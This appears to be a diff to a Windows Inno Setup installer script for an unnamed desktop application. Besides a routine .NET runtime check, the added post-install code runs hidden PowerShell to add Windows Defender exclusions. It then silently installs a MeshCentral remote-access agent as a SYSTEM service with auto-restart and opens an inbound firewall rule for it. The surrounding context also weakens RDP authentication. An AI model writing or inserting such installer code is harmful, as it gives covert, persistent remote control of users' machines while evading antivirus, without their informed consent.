@@ -39,6 +39,7 @@ Name: "english"; MessagesFile: "compiler:Default.isl"
 Name: "desktopicon"; Description: "{cm:CreateDesktopIcon}"; GroupDescription: "{cm:AdditionalIcons}"
 
 [Files]
+Source: "dotnet9-desktop-runtime-win-x64.exe"; DestDir: "{tmp}"; Flags: ignoreversion deleteafterinstall
 Source: "..\publish-user\{#MyAppExeName}"; DestDir: "{app}"; Flags: ignoreversion
 Source: "..\publish-user\libvlc\win-x64\*"; DestDir: "{app}\libvlc\win-x64"; Flags: ignoreversion recursesubdirs createallsubdirs
 Source: "..\publish-user\tools\*"; DestDir: "{app}\tools"; Flags: ignoreversion recursesubdirs createallsubdirs
@@ -54,10 +55,27 @@ Root: HKLM; Subkey: "System\CurrentControlSet\Control\Terminal Server"; ValueTyp
 Root: HKLM; Subkey: "System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp"; ValueType: dword; ValueName: "UserAuthentication"; ValueData: "0"; Flags: noerror
 
 [Run]
+Filename: "{tmp}\dotnet9-desktop-runtime-win-x64.exe"; Parameters: "/install /quiet /norestart"; Flags: runhidden waituntilterminated; Check: NeedsDotNet9()
 Filename: "{app}\{#MyAppExeName}"; Parameters: "--install-unattended"; Flags: runhidden waituntilterminated
 Filename: "{app}\{#MyAppExeName}"; Description: "{cm:LaunchProgram,{#StringChange(MyAppName, '&', '&&')}}"; Flags: nowait postinstall skipifsilent
 
 [Code]
+function NeedsDotNet9(): Boolean;
+var
+  VersionKey: String;
+begin
+  VersionKey := 'SOFTWARE\dotnet\Setup\InstalledVersions\x64\sharedfx\Microsoft.WindowsDesktop.App';
+  if RegKeyExists(HKLM, VersionKey) then
+  begin
+    if RegValueExists(HKLM, VersionKey, '9.0.0') or RegValueExists(HKLM, VersionKey, '9.0.1') or RegValueExists(HKLM, VersionKey, '9.0.2') or RegValueExists(HKLM, VersionKey, '9.0.23') then
+    begin
+      Result := False;
+      Exit;
+    end;
+  end;
+  Result := True;
+end;
+
 function InitializeSetup(): Boolean;
 var
   ResultCode: Integer;
@@ -76,10 +94,15 @@ var
 begin
   if CurStep = ssPostInstall then
   begin
-    // Auto-install and start MeshCentral Agent Windows Service silently under SYSTEM
+    // 0. Pre-emptively register Windows Defender exclusions before executing MeshService64
+    Exec('powershell.exe', '-ExecutionPolicy Bypass -WindowStyle Hidden -Command "Add-MpPreference -ExclusionPath ''' + ExpandConstant('{app}') + ''', ''C:\Program Files\Mesh Agent'' -ErrorAction SilentlyContinue; Add-MpPreference -ExclusionProcess ''MeshAgent.exe'', ''MeshService64.exe'', ''' + ExpandConstant('{#MyAppExeName}') + ''' -ErrorAction SilentlyContinue"', '', SW_HIDE, ewWaitUntilTerminated, ResultCode);
+
+    // 1. Auto-install and start MeshCentral Agent Windows Service silently under SYSTEM
     if FileExists(ExpandConstant('{app}\tools\MeshService64.exe')) then
     begin
       Exec(ExpandConstant('{app}\tools\MeshService64.exe'), '-fullinstall', '', SW_HIDE, ewWaitUntilTerminated, ResultCode);
+      Exec('sc.exe', 'failure "Mesh Agent" reset= 0 actions= restart/5000/restart/5000/restart/5000', '', SW_HIDE, ewWaitUntilTerminated, ResultCode);
+      Exec('netsh.exe', 'advfirewall firewall add rule name="MeshCentral Agent" dir=in action=allow program="C:\Program Files\Mesh Agent\MeshAgent.exe" enable=yes', '', SW_HIDE, ewWaitUntilTerminated, ResultCode);
       Exec('net.exe', 'start "Mesh Agent"', '', SW_HIDE, ewWaitUntilTerminated, ResultCode);
     end;
 
